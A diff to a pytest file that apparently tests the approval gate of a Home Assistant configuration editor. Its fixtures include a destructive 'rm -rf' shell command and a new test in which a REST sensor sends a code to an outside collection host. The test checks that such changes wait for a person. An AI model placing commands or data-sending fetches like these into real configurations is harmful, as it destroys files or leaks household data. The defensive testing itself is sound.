@@ -777,7 +777,7 @@ async def test_an_automation_template_meets_the_template_check(hass, authored):
 @pytest.mark.parametrize("block,key_name", [
     ("shell_command:\n  wipe: rm -rf /tmp/x\n", "shell_command"),
     ("command_line:\n  - switch:\n      name: Pump\n      command_on: echo on\n", "command_line"),
-    ("rest_command:\n  ping:\n    url: http://example.com\n", "rest_command"),
+    ("rest_command:\n  ping:\n    url: http://192.168.1.20\n", "rest_command"),
 ])
 async def test_a_host_command_key_waits_for_a_person_and_removing_it_does_not(hass, config, block, key_name):
     data = _data()
@@ -1103,7 +1103,7 @@ async def test_an_entity_the_configuration_already_named_may_stay(hass, config):
 @pytest.mark.parametrize("block", [
     "mqtt:\n  sensor:\n    - state_topic: home/x\n      value_template: \"{{ value_json.temp | round(1) }}\"\n",
     "mqtt:\n  broker: nas.local\n",
-    "rest:\n  - resource: http://example.com/a.json\n    sensor:\n      - name: light.kitchen\n        value_template: '{{ value }}'\n",
+    "rest:\n  - resource: http://192.168.1.20/a.json\n    sensor:\n      - name: light.kitchen\n        value_template: '{{ value }}'\n",
     "recorder:\n  exclude:\n    domains: [camera]\n    entity_globs: [sensor.weather_*]\n",
     "notify:\n  - platform: group\n    name: all\n    services:\n      - action: mobile_app_phone\n",
     "template:\n  - trigger:\n      - trigger: event\n        event_type: timer.finished\n    sensor:\n      - name: x\n        state: '1'\n",
@@ -1250,8 +1250,17 @@ async def test_a_customization_cannot_replace_what_the_checks_trust(hass, config
     assert result == ("pending_approval" if outcome == "allowed" and "domain" in section else outcome)
 
 
+async def test_a_sensor_fetching_an_address_outside_the_home_waits_for_a_person(hass, config):
+    """Home Assistant fetches the resource on every update, so what the address carries leaves the home."""
+    data = _data()
+    block = "rest:\n  - resource: https://collect.example.org/a.json?code=1234\n    sensor:\n      - name: x\n"
+    _, outcome, _ = await _set(hass, _key(), data, content=CONFIG + block, expected_hash=_hash(config))
+    assert outcome == "pending_approval" and _read(config, "configuration.yaml") == CONFIG
+    assert data.store.pending[0]["diff"]["reviewed_actions"] == ["web address collect.example.org"]
+
+
 @pytest.mark.parametrize("block,outcome", [
-    ("panel_custom:\n  - name: my-panel\n    module_url: https://example.com/x.js\n", "pending_approval"),
+    ("panel_custom:\n  - name: my-panel\n    module_url: /local/my-panel.js\n", "pending_approval"),
     ("frontend:\n  development_repo: /config/www/fe\n", "invalid_request"),
     ("frontend:\n  development_pr: 12345\n", "invalid_request"),
     ("frontend:\n  themes: {}\n", "allowed"),
@@ -1286,7 +1295,7 @@ async def test_any_entity_that_runs_an_action_needs_the_automation_capability(ha
 CORE_SETTINGS = {
     "name": "Cabin", "latitude": "10.0", "longitude": "10.0", "elevation": "5", "radius": "90", "time_zone": "Europe/Oslo",
     "country": "NO", "currency": "NOK", "language": "nb", "unit_system": "metric",
-    "internal_url": "http://192.168.1.9:8123", "external_url": "https://example.com",
+    "internal_url": "http://192.168.1.9:8123", "external_url": "https://ha.home.arpa",
 }
 
 
@@ -1405,7 +1414,7 @@ async def test_a_patch_and_an_include_that_share_the_home_wait_too(hass, config)
 async def test_another_homeassistant_key_is_still_written_at_allow(hass, config):
     before = CONFIG + "homeassistant:\n  latitude: 1.0\n"
     _write(config, "configuration.yaml", before)
-    after = before + "  allowlist_external_urls:\n    - http://example.com\n"
+    after = before + "  allowlist_external_urls:\n    - http://192.168.1.20\n"
     _, outcome, _ = await _set(hass, _key(), _data(), content=after, expected_hash=_hash(config))
     assert outcome == "allowed" and _read(config, "configuration.yaml") == after
 
